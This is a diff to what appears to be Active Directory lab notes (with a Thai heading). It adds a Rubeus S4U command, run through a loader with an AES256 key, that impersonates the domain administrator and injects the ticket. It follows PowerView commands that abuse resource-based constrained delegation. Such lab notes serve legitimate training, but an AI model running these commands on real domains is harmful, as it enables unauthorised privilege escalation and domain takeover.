@@ -29,7 +29,9 @@ Find-InterestingDomainACL | ?{$_.identityreferencename -match 'ciadmin'}
 Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-studentx$' -Verbose
 ```
 
-
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-studentx668 /aes256:4ad775a45fe5d7a02d72962e221544599e60c02351da4e3e784ddfe78196fae6  /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
+```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
